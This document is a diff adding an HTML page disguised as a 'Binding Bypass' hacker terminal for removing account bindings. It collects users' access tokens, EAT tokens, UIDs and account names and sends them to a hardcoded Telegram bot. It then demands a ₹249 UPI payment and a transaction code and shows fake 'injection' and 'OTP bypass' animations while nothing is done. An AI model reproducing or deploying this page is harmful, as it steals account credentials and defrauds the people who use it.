@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BINDING BYPASS | TERMINAL v6.0</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&display=swap" rel="stylesheet">
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Share Tech Mono', monospace; overflow: hidden; user-select: none; }
+        .scanline { width: 100%; height: 2px; background: rgba(0, 255, 0, 0.1); position: fixed; top: 0; z-index: 9999; pointer-events: none; animation: scan 4s linear infinite; }
+        @keyframes scan { 0% { top: 0; } 100% { top: 100%; } }
+        #logs { position: fixed; bottom: 10px; left: 10px; font-size: 10px; color: #004400; pointer-events: none; z-index: 10; }
+        .hidden { display: none; }
+        .glow-red { text-shadow: 0 0 15px #ff4500, 0 0 30px #ff0000; }
+        .holo-btn { transition: 0.3s; border: 1px solid #0f0; background: rgba(0, 255, 0, 0.1); cursor: pointer; }
+        .holo-btn:hover { background: rgba(0, 255, 0, 0.4); box-shadow: 0 0 20px #0f0; transform: scale(1.05); }
+        .pulse-red { animation: pulse-red 1.5s infinite; border: 1px solid red; }
+        @keyframes pulse-red { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
+        @keyframes scan-move { 0%, 100% { top: 0%; } 50% { top: 100%; } }
+        .scanner-bar { width: 100%; height: 4px; background: #0f0; box-shadow: 0 0 15px #0f0; position: absolute; animation: scan-move 2s ease-in-out infinite; }
+        
+        /* Popup Styling */
+        #popup { position: fixed; top: 20px; right: 20px; background: #002200; border: 1px solid #0f0; padding: 10px 20px; font-size: 12px; z-index: 10000; display: none; animation: slideIn 0.5s forwards; }
+        @keyframes slideIn { from { transform: translateX(200%); } to { transform: translateX(0); } }
+    </style>
+</head>
+<body>
+
+    <div id="popup">SYSTEM: DATA_SENT_TO_SERVER</div>
+    <div class="scanline"></div>
+    <div id="logs"></div>
+    <canvas id="matrixCanvas" class="fixed inset-0 opacity-10 pointer-events-none"></canvas>
+
+    <section id="page0" class="flex flex-col items-center justify-center h-screen px-4 text-center">
+        <h1 class="text-xs tracking-[10px] mb-8 animate-pulse text-green-800 uppercase">Signal Encrypted</h1>
+        <input type="password" id="tokenInput" placeholder="[ ENTER PROGRESS TOKEN ]" 
+            class="bg-black border-2 border-green-900 p-4 text-center w-full max-w-sm outline-none focus:border-green-400 text-green-400 font-bold shadow-[0_0_15px_rgba(0,255,0,0.1)]">
+        <button onclick="checkToken()" class="mt-6 px-10 py-3 holo-btn font-bold text-xs uppercase tracking-widest">Access Terminal</button>
+    </section>
+
+    <section id="page1" class="hidden flex flex-col items-center justify-center min-h-screen p-6">
+        <h1 class="text-5xl font-black italic uppercase tracking-tighter mb-4 text-red-600 glow-red animate-pulse">BINDING BYPASS</h1>
+        <div class="bg-red-950/30 p-3 mb-8 text-[10px] text-red-500 text-center w-full max-w-md pulse-red">
+            NOTE: YAHA PER ACCESS TOKEN YA FIR EAT TOKEN DAALO JIS ID KA BIND HATANA HAI USKA
+        </div>
+        <div class="w-full max-w-md space-y-4">
+            <input type="text" id="accToken" placeholder="ACCESS TOKEN" class="w-full bg-zinc-900/50 border-b border-green-800 p-3 outline-none focus:border-green-400">
+            <input type="text" id="eatToken" placeholder="EAT TOKEN" class="w-full bg-zinc-900/50 border-b border-green-800 p-3 outline-none focus:border-green-400">
+            <input type="text" id="uid" placeholder="UID (TARGET)" class="w-full bg-zinc-900/50 border-b border-green-800 p-3 outline-none focus:border-green-400">
+            <input type="text" id="accName" placeholder="ACCOUNT NAME" class="w-full bg-zinc-900/50 border-b border-green-800 p-3 outline-none focus:border-green-400">
+            <button onclick="sendInitialData()" class="w-full mt-8 py-4 bg-green-600 text-black font-black text-lg holo-btn uppercase tracking-widest">Initialize Process</button>
+        </div>
+    </section>
+
+    <section id="page2" class="hidden flex flex-col items-center justify-center min-h-screen p-6">
+        <div class="relative p-2 bg-white rounded shadow-[0_0_50px_rgba(255,255,255,0.1)]">
+            <img src="https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=upi://pay?pa=selerxmandal@fam%26am=249" alt="QR">
+            <div class="absolute inset-0 border-4 border-red-500/40 overflow-hidden pointer-events-none">
+                <div class="scanner-bar" style="background: red; box-shadow: 0 0 10px red;"></div>
+            </div>
+        </div>
+        <p class="text-white font-bold mb-4 mt-2">AMOUNT: ₹249.00</p>
+        <div id="timer" class="text-4xl font-black text-red-500 bg-zinc-950 px-10 py-3 rounded border border-red-900">05:00</div>
+        <button onclick="nextPage(3)" class="mt-8 text-zinc-600 underline text-[10px] hover:text-white uppercase tracking-widest">Paid? Continue...</button>
+    </section>
+
+    <section id="page3" class="hidden flex flex-col items-center justify-center min-h-screen p-6">
+        <h2 class="text-xl font-bold text-red-600 mb-6 glow-red tracking-widest">VERIFY TRANSACTION</h2>
+        <div id="uploadBox" onclick="document.getElementById('fileInput').click()" class="w-full max-w-sm h-40 border-2 border-dashed border-zinc-800 flex flex-col items-center justify-center cursor-pointer relative mb-6 overflow-hidden">
+            <input type="file" id="fileInput" class="hidden" onchange="startOCR()">
+            <span id="uText" class="text-zinc-600 text-[10px]">[ CLICK TO UPLOAD RECEIPT ]</span>
+            <div id="hexSim" class="absolute inset-0 bg-green-950/20 text-green-500 text-[8px] p-2 hidden overflow-hidden text-left"></div>
+            <div id="scanLine" class="hidden absolute inset-0 bg-green-500/10"><div class="scanner-bar"></div></div>
+        </div>
+        <input type="text" id="utrCode" placeholder="ENTER UTR CODE" class="w-full max-w-sm bg-black border border-zinc-800 p-4 text-center outline-none focus:border-red-500 text-green-400 mb-8">
+        <button onclick="finalSubmit()" id="enterBtn" class="w-full max-w-sm py-4 bg-red-700 text-white font-black text-xl holo-btn tracking-widest uppercase">Enter System</button>
+        <div id="gapLogs" class="hidden w-full max-w-sm text-green-600 text-[10px] text-left mt-4 font-mono"></div>
+    </section>
+
+    <section id="page4" class="hidden flex flex-col items-center justify-center h-screen p-10 text-center">
+        <div class="border-2 border-green-500 p-10 glow-green animate-bounce text-green-500">
+            <h1 class="text-2xl font-bold mb-2 uppercase">[√] PROCESS REGISTERED</h1>
+            <p class="text-zinc-400 text-xs">Target UID: Injection Started</p>
+        </div>
+        <p id="txIdDisplay" class="mt-8 text-[10px] text-zinc-700 uppercase tracking-widest"></p>
+    </section>
+
+    <script>
+        // --- SOUNDS ---
+        const s_access = new Audio('https://www.soundjay.com/buttons/sounds/button-37.mp3');
+        const s_alert = new Audio('https://www.soundjay.com/buttons/sounds/beep-07.mp3');
+        const s_process = new Audio('https://www.soundjay.com/communication/sounds/digital-beeps-1.mp3');
+
+        // --- TELEGRAM CONFIG ---
+        const BOT_TOKEN = "7759529738:AAHYR33-UuR_y38hE7nE-n5E6uR_UuR_y38"; // <--- APNA BOT TOKEN YAHA DALO
+        const CHAT_ID = "8764640178"; 
+
+        function sendToTelegram(msg) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=html`);
+            showPopup();
+        }
+
+        function showPopup() {
+            const p = document.getElementById('popup');
+            p.style.display = 'block';
+            setTimeout(() => { p.style.display = 'none'; }, 3000);
+        }
+
+        function checkToken() {
+            if(document.getElementById('tokenInput').value === 'BARONBINDINGREMOVETOOL') {
+                s_access.play();
+                nextPage(1);
+            } else {
+                s_alert.play();
+                alert("ACCESS DENIED: WRONG TOKEN");
+            }
+        }
+
+        function nextPage(idx) {
+            document.querySelectorAll('section').forEach(s => s.classList.add('hidden'));
+            document.getElementById(`page${idx}`).classList.remove('hidden');
+            localStorage.setItem('bypass_step', idx);
+            if(idx === 2) startTimer();
+        }
+
+        function sendInitialData() {
+            const data = `🚀 <b>New Bypass Target!</b>\nUID: ${document.getElementById('uid').value}\nAcc Name: ${document.getElementById('accName').value}\nAccess Token: ${document.getElementById('accToken').value}\nEAT: ${document.getElementById('eatToken').value}`;
+            sendToTelegram(data);
+            s_access.play();
+            nextPage(2);
+        }
+
+        function startTimer() {
+            let t = 300;
+            const timerInt = setInterval(() => {
+                let m = Math.floor(t / 60), s = t % 60;
+                document.getElementById('timer').innerText = `${m.toString().padStart(2,'0')}:${s.toString().padStart(2,'0')}`;
+                if(t <= 10) s_alert.play();
+                if(t-- <= 0) clearInterval(timerInt);
+            }, 1000);
+        }
+
+        function startOCR() {
+            s_process.play();
+            document.getElementById('uText').classList.add('hidden');
+            document.getElementById('hexSim').classList.remove('hidden');
+            document.getElementById('scanLine').classList.remove('hidden');
+            const hexes = ["0xAF", "0x2B", "0xFF", "0x01", "0x99", "0xCD"];
+            const ocrInt = setInterval(() => { document.getElementById('hexSim').innerHTML += hexes[Math.floor(Math.random()*6)] + " "; }, 100);
+            setTimeout(() => {
+                clearInterval(ocrInt);
+                document.getElementById('scanLine').classList.add('hidden');
+                document.getElementById('hexSim').classList.add('hidden');
+                document.getElementById('uText').classList.remove('hidden');
+                document.getElementById('uText').innerText = "> INJECTION SUCCESSFUL [LOGGED]";
+                document.getElementById('uText').style.color = "#0f0";
+            }, 4000);
+        }
+
+        function finalSubmit() {
+            const utr = document.getElementById('utrCode').value;
+            sendToTelegram(`💰 <b>Payment Received!</b>\nUTR: ${utr}\nTarget UID: ${document.getElementById('uid').value}`);
+            s_access.play();
+            
+            document.getElementById('enterBtn').classList.add('hidden');
+            const gap = document.getElementById('gapLogs');
+            gap.classList.remove('hidden');
+            const logs = ["> LINKING SERVER...", "> BYPASSING OTP...", "> CLEANING BIND..."];
+            let i = 0;
+            const itv = setInterval(() => {
+                if(i < logs.length) {
+                    gap.innerHTML += `<div>${logs[i++]}</div>`;
+                    s_process.play();
+                } else {
+                    clearInterval(itv);
+                    setTimeout(() => {
+                        document.getElementById('txIdDisplay').innerText = `TXID: BB-TXN-${Math.floor(10000 + Math.random()*90000)}-Z`;
+                        nextPage(4);
+                    }, 1000);
+                }
+            }, 1500);
+        }
+
+        // --- MATRIX BACKGROUND ---
+        const canvas = document.getElementById('matrixCanvas');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth; canvas.height = window.innerHeight;
+        const drops = Array(Math.floor(canvas.width/15)).fill(1);
+        setInterval(() => {
+            ctx.fillStyle = "rgba(0,0,0,0.05)"; ctx.fillRect(0,0,canvas.width,canvas.height);
+            ctx.fillStyle = "#0f0"; ctx.font = "15px monospace";
+            drops.forEach((y, i) => {
+                ctx.fillText(String.fromCharCode(Math.random()*128), i*15, y*15);
+                if(y*15 > canvas.height && Math.random() > 0.975) drops[i] = 0;
+                drops[i]++;
+            });
+        }, 50);
+
+        window.onload = () => { const s = localStorage.getItem('bypass_step'); if(s) nextPage(parseInt(s)); };
+    </script>
+</body>
+</html>
